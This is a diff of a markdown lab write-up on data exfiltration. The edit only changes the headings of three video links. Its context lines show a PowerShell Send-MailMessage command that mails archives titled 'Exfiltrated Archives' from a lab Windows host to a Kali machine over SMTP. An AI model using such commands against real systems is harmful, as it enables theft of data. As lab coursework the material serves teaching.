@@ -313,7 +313,7 @@ tar -xzvf enum_out.tar.gz -C ~/Desktop/tar_output/
 
 ### video showing decompression and intact files: 
 
-[LINK](https://drive.google.com/file/d/1orW5cH5hrM0taaKWdVsNSAZqozPfUig_/view?usp=drive_link)
+# [LINK](https://drive.google.com/file/d/1orW5cH5hrM0taaKWdVsNSAZqozPfUig_/view?usp=drive_link)
 
 ---
 ### Questions 
@@ -376,7 +376,7 @@ On Windows, send the attachments using Powershell's Send-MailMessage
 Send-MailMessage -From "champuser@lab.local" -To "kali@lab.local" -Subject "Exfiltrated Archives" -Body "All files attached" -Attachments "C:\temp\archives\enum_out.tar.gz","C:\temp\archives\enum_out_7z.zip","C:\temp\archives\enum_out_pscompress.zip","C:\temp\archives\enum_output.cab" -SmtpServer 10.0.17.39 -Port 25
 ```
 ---
-### [Video](https://drive.google.com/file/d/1Ot4ss03479eeRJDwIJAKZ21vKR1G_k0D/view?usp=drive_link)
+# [Video](https://drive.google.com/file/d/1Ot4ss03479eeRJDwIJAKZ21vKR1G_k0D/view?usp=drive_link)
  
 ---
 ### HTTP 
@@ -404,4 +404,4 @@ Then on our Kali box verify that all the files land in the proper directory wher
 
 ---
 
-[video](https://drive.google.com/file/d/1WOR4jzeDN2G3X3pWX0UopppXzUPLsSSR/view?usp=drive_link)
+# [video](https://drive.google.com/file/d/1WOR4jzeDN2G3X3pWX0UopppXzUPLsSSR/view?usp=drive_link)
